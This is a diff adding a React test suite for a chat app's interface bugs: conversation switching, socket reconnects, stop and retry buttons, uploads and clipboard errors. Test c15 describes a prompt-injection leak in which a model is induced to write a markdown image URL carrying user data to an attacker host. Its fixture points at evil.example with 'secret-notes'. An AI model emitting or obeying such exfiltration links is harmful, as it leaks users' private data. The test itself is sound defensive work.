@@ -1,0 +1,320 @@
+/* Chat interface bug hunt, 2026-09-23. Each probe states what must hold and was
+ * written to fail against the code as it stood, so a pass is a fix. */
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
+import { act, fireEvent, render, renderHook, screen, waitFor } from '@testing-library/react';
+import userEvent from '@testing-library/user-event';
+import { PrimnoxFluentProvider } from '@primnox/ui';
+import { CrsSocket, api, emptyState, emptyTurn, type ConversationState, type Turn } from '../src/lib/crs';
+import { useChat } from '../src/app/data/useChat';
+import { ChatView } from '../src/app/views/ChatView';
+import { MarkdownMessage } from '../src/app/MarkdownMessage';
+
+// ── fakes ────────────────────────────────────────────────────────────────────
+class FakeWS {
+  static OPEN = 1;
+  static instances: FakeWS[] = [];
+  readyState = 0;
+  sent: any[] = [];
+  onopen: (() => void) | null = null;
+  onmessage: ((m: { data: string }) => void) | null = null;
+  onclose: (() => void) | null = null;
+  onerror: (() => void) | null = null;
+  constructor(public url: string) {
+    FakeWS.instances.push(this);
+  }
+  send(s: string) {
+    this.sent.push(JSON.parse(s));
+  }
+  open() {
+    this.readyState = 1;
+    this.onopen?.();
+  }
+  close() {
+    this.readyState = 3;
+    this.onclose?.();
+  }
+}
+
+beforeEach(() => {
+  FakeWS.instances = [];
+  vi.stubGlobal('WebSocket', FakeWS as unknown as typeof WebSocket);
+  // Anything a component fetches that a test doesn't care about answers "{}".
+  vi.stubGlobal('fetch', vi.fn(async () => new Response('{}', { status: 200, headers: { 'Content-Type': 'application/json' } })));
+});
+
+afterEach(() => {
+  vi.unstubAllGlobals();
+  vi.useRealTimers();
+});
+
+const turn = (id: string, over: Partial<Turn> = {}): Turn => ({ ...emptyTurn(id, `question ${id}`, 1_758_600_000_000), ...over });
+
+const chatState = (turns: Turn[], over: Partial<ConversationState> = {}): ConversationState => ({
+  ...emptyState(), id: 'c1', turns, connected: true, synced: true, ...over,
+});
+
+function renderChat(state: ConversationState, props: Partial<Parameters<typeof ChatView>[0]> = {}) {
+  const handlers = {
+    onSend: vi.fn(async () => {}),
+    onCancel: vi.fn(async () => {}),
+    onRetry: vi.fn(async () => {}),
+  };
+  const view = (s: ConversationState) => (
+    <PrimnoxFluentProvider>
+      <ChatView
+        state={s}
+        conversationTitle="Chat"
+        {...handlers}
+        onOpenSearch={() => {}}
+        onOpenMemory={() => {}}
+        contextOpen={false}
+        onToggleContext={() => {}}
+        onResume={() => {}}
+        onEndIncognito={() => {}}
+        onManageModels={() => {}}
+        onRenameConversation={async () => {}}
+        onStartIncognito={() => {}}
+        onDeleteConversation={() => {}}
+        railCollapsed={false}
+        onExpandRail={() => {}}
+        onOpenToolSettings={() => {}}
+        {...props}
+      />
+    </PrimnoxFluentProvider>
+  );
+  const utils = render(view(state));
+  return { ...utils, ...handlers, rerenderWith: (s: ConversationState) => utils.rerender(view(s)) };
+}
+
+const composer = () => screen.getByPlaceholderText(/Ask anything/);
+
+// ── the conversation's own state ─────────────────────────────────────────────
+describe('switching conversations', () => {
+  const list = { conversations: [{ id: 'A', title: 'A' }, { id: 'B', title: 'B' }], folders: [] };
+
+  it('c01 — a slow history for the chat left behind cannot replace the one just opened', async () => {
+    vi.spyOn(api, 'listConversations').mockResolvedValue(list as never);
+    let finishA!: (v: unknown) => void;
+    vi.spyOn(api, 'history').mockImplementation((id: string) =>
+      id === 'A'
+        ? (new Promise((r) => (finishA = r)) as never)
+        : (Promise.resolve({ turns: [], head: 5, incognito: false, gone: false }) as never),
+    );
+    const { result } = renderHook(() => useChat());
+    act(() => {
+      void result.current.openConversation('A');
+    });
+    await act(async () => {
+      await result.current.openConversation('B');
+    });
+    await act(async () => finishA({ turns: [turn('old')], head: 4, incognito: false, gone: false }));
+    expect(result.current.state.id).toBe('B');
+    expect(result.current.state.turns).toEqual([]);
+  });
+
+  it('c02 — the socket is told about the chat just opened, not the one before it', async () => {
+    vi.spyOn(api, 'listConversations').mockResolvedValue(list as never);
+    vi.spyOn(api, 'history').mockResolvedValue({ turns: [], head: 5, incognito: false, gone: false } as never);
+    const { result } = renderHook(() => useChat());
+    act(() => FakeWS.instances[0].open());
+    await act(async () => {
+      await result.current.openConversation('A');
+    });
+    await act(async () => {
+      await result.current.openConversation('B');
+    });
+    const hellos = FakeWS.instances[0].sent.filter((m) => m.type === 'hello');
+    // Replay is filtered to the conversations named here; naming the old one
+    // loses whatever the new one did in the moment the switch took.
+    expect(hellos.at(-1).conversations).toEqual(['B']);
+  });
+
+  it('c17 — "New chat" on a chat that is still empty does not make another empty one', async () => {
+    vi.spyOn(api, 'listConversations').mockResolvedValue({ conversations: [{ id: 'E', title: 'New Chat', turn_count: 0 }], folders: [] } as never);
+    vi.spyOn(api, 'history').mockResolvedValue({ turns: [], head: 5, incognito: false, gone: false } as never);
+    const create = vi.spyOn(api, 'createConversation').mockResolvedValue({ id: 'F' } as never);
+    const { result } = renderHook(() => useChat());
+    await act(async () => {
+      await result.current.openConversation('E');
+    });
+    await act(async () => {
+      await result.current.newChat();
+    });
+    expect(create).not.toHaveBeenCalled();
+    expect(result.current.state.id).toBe('E');
+  });
+});
+
+describe('the socket', () => {
+  it('c05 — closing it during a reconnect wait does not bring it back', () => {
+    vi.useFakeTimers();
+    const socket = new CrsSocket({
+      onEvent: () => {}, onStatus: () => {}, getCursor: () => 0, getConversations: () => [], onResyncRequired: () => {},
+    });
+    socket.connect();
+    FakeWS.instances[0].open();
+    FakeWS.instances[0].onclose?.();              // the server went away; a retry is scheduled
+    socket.close();                               // …and the chat is closed before it fires
+    vi.advanceTimersByTime(30_000);
+    expect(FakeWS.instances).toHaveLength(1);
+  });
+});
+
+// ── the transcript ───────────────────────────────────────────────────────────
+describe('questions the model asks', () => {
+  it('c01q — choosing an answer answers the question, it does not send a new message', async () => {
+    const resolve = vi.spyOn(api, 'resolvePermission').mockResolvedValue({ ok: true } as never);
+    const t = turn('t1', {
+      status: 'awaiting_input',
+      questions: [{ id: 'job-9', question: 'Which file did you mean?', options: [{ id: 'a', label: 'notes.md' }], answered: null }],
+    });
+    const { onSend } = renderChat(chatState([t]));
+    await userEvent.click(screen.getByRole('button', { name: 'notes.md' }));
+    // The turn is parked on this job id. A new message queues BEHIND it, and
+    // the question times out after ten minutes, unanswered.
+    expect(resolve).toHaveBeenCalledWith('job-9', 'a');
+    expect(onSend).not.toHaveBeenCalled();
+  });
+});
+
+describe('retrying', () => {
+  it('c14 — a failure that was already retried is not offered for retry again', () => {
+    const failed = turn('f1', { status: 'failed', error: { code: 'provider', message: 'Timed out.', retryable: true } });
+    const again = turn('r1', { status: 'completed', assistantText: 'Done.', retryOf: 'f1' } as Partial<Turn>);
+    const failed2 = turn('f2', { status: 'failed', error: { code: 'provider', message: 'Timed out.', retryable: true } });
+    const again2 = turn('r2', { status: 'completed', assistantText: 'Done.', retryOf: 'f2' } as Partial<Turn>);
+    renderChat(chatState([failed, again, failed2, again2]));
+    expect(screen.queryByRole('button', { name: 'Retry' })).not.toBeInTheDocument();
+    expect(screen.queryByText(/replies failed/)).not.toBeInTheDocument();
+  });
+});
+
+describe('stopping', () => {
+  it('c09 — Stop stops the reply that is streaming, not only the message queued behind it', async () => {
+    const running = turn('t1', { status: 'streaming', assistantText: 'Once upon' });
+    const queued = turn('t2', { status: 'queued' });
+    const { onCancel } = renderChat(chatState([running, queued]));
+    await userEvent.click(screen.getByRole('button', { name: 'Stop' }));
+    expect(onCancel).toHaveBeenCalledWith('t1');
+  });
+
+  it('c10 — Stop is still there once the person starts typing a follow-up', async () => {
+    renderChat(chatState([turn('t1', { status: 'streaming', assistantText: 'Once upon' })]));
+    await userEvent.type(composer(), 'and then');
+    expect(screen.getByRole('button', { name: 'Stop' })).toBeInTheDocument();
+  });
+});
+
+describe('the composer', () => {
+  it('c07 — Enter that finishes an IME composition does not send', () => {
+    const { onSend } = renderChat(chatState([turn('t1', { status: 'completed', assistantText: 'Hi' })]));
+    fireEvent.change(composer(), { target: { value: '你好' } });
+    fireEvent.keyDown(composer(), { key: 'Enter', isComposing: true, keyCode: 229 });
+    expect(onSend).not.toHaveBeenCalled();
+  });
+
+  /* A guard, not a bug: suspected (the highlight index outliving a narrowed
+     filter), then shown fine — the palette resets it. Kept so it stays true. */
+  it('guard — Enter runs the highlighted command even after the list was narrowed', async () => {
+    const { onSend } = renderChat(chatState([turn('t1', { status: 'completed', assistantText: 'Hi' })]));
+    await userEvent.type(composer(), '/');
+    for (let i = 0; i < 4; i++) await userEvent.keyboard('{ArrowDown}');
+    await userEvent.type(composer(), 'ex');                  // only "Explain" is left
+    await userEvent.keyboard('{Enter}');
+    expect(onSend).not.toHaveBeenCalled();
+    expect(composer()).toHaveValue('Explain this in detail: ');
+  });
+
+  it('c12 — a file that failed to upload is not silently left behind by Send', async () => {
+    vi.spyOn(api, 'upload').mockRejectedValue(new Error('File too large.'));
+    const { onSend, container } = renderChat(chatState([turn('t1', { status: 'completed', assistantText: 'Hi' })]));
+    const input = container.querySelector('input[type=file]') as HTMLInputElement;
+    await act(async () => {
+      fireEvent.change(input, { target: { files: [new File(['x'], 'report.pdf')] } });
+    });
+    await screen.findByText(/report\.pdf: File too large/);
+    await userEvent.type(composer(), 'see attached{Enter}');
+    expect(onSend).not.toHaveBeenCalled();
+  });
+
+  it('c18 — an upload that finishes after switching chats is not orphaned on the server', async () => {
+    let finish!: (v: unknown) => void;
+    vi.spyOn(api, 'upload').mockReturnValue(new Promise((r) => (finish = r)) as never);
+    const del = vi.spyOn(api, 'deleteAsset').mockResolvedValue({} as never);
+    const { container, rerenderWith } = renderChat(chatState([turn('t1', { status: 'completed', assistantText: 'Hi' })]));
+    const input = container.querySelector('input[type=file]') as HTMLInputElement;
+    await act(async () => {
+      fireEvent.change(input, { target: { files: [new File(['x'], 'late.pdf')] } });
+    });
+    rerenderWith(chatState([turn('t9', { status: 'completed', assistantText: 'Other chat' })], { id: 'c2' }));
+    await act(async () => finish({ id: 'asset-late', original_name: 'late.pdf' }));
+    expect(del).toHaveBeenCalledWith('asset-late');
+    expect(screen.queryByText(/late\.pdf/)).not.toBeInTheDocument();
+  });
+});
+
+describe('copying', () => {
+  it('c13 — a clipboard that refuses is said, not an unhandled rejection', async () => {
+    Object.defineProperty(navigator, 'clipboard', {
+      configurable: true,
+      value: { writeText: vi.fn(async () => { throw new DOMException('denied', 'NotAllowedError'); }) },
+    });
+    renderChat(chatState([turn('t1', { status: 'completed', assistantText: 'Hello there' })]));
+    await userEvent.click(screen.getByRole('button', { name: 'Copy reply' }));
+    expect(await screen.findByText(/couldn.t copy/i)).toBeInTheDocument();
+  });
+});
+
+describe('while a reply streams', () => {
+  it('c11 — finished turns ask for their runs once, not once per token', async () => {
+    const executions = vi.spyOn(api, 'executions').mockImplementation(
+      () => new Promise((r) => setTimeout(() => r({ executions: [] }), 30)) as never,
+    );
+    const done = Array.from({ length: 10 }, (_, i) => turn(`d${i}`, { status: 'completed', assistantText: 'ok' }));
+    let live = turn('live', { status: 'streaming', assistantText: '' });
+    const { rerenderWith } = renderChat(chatState([...done, live]));
+    for (let i = 0; i < 8; i++) {
+      live = { ...live, assistantText: live.assistantText + 'tok ' };
+      rerenderWith(chatState([...done, live]));
+      await new Promise((r) => setTimeout(r, 5));
+    }
+    await new Promise((r) => setTimeout(r, 80));
+    expect(executions.mock.calls.length).toBeLessThanOrEqual(10);
+  });
+});
+
+describe('what a reply may load', () => {
+  it('c15 — an image in a reply is not fetched from the internet without a click', () => {
+    // The oldest prompt-injection leak: the model is talked into writing
+    // ![](https://attacker/?q=<your data>) and the app fetches it by itself.
+    const { container } = render(
+      <PrimnoxFluentProvider>
+        <MarkdownMessage text={'Here you go ![chart](https://evil.example/p.png?q=secret-notes)'} />
+      </PrimnoxFluentProvider>,
+    );
+    expect(container.querySelector('img[src^="https://evil.example"]')).toBeNull();
+    expect(screen.getByText(/chart/)).toBeInTheDocument();
+  });
+});
+
+describe('opening the app', () => {
+  it('c20 — lands on the most recent chat, not the oldest pin', async () => {
+    const { App } = await import('../src/app/App');
+    vi.spyOn(api, 'listConversations').mockResolvedValue({
+      conversations: [
+        // The server puts pins first, oldest pin on top — so row 0 is not "the most recent".
+        { id: 'pinned-reference', title: 'Style guide', pinned_at: 1_700_000_000_000, updated_at: 1_700_000_000_000 },
+        { id: 'yesterday', title: 'What I was doing', pinned_at: null, updated_at: 1_758_600_000_000 },
+      ],
+      folders: [],
+    } as never);
+    const history = vi.spyOn(api, 'history').mockResolvedValue({ turns: [], head: 1, incognito: false, gone: false } as never);
+    render(
+      <PrimnoxFluentProvider>
+        <App />
+      </PrimnoxFluentProvider>,
+    );
+    await waitFor(() => expect(history).toHaveBeenCalled());
+    expect(history.mock.calls[0][0]).toBe('yesterday');
+  });
+});
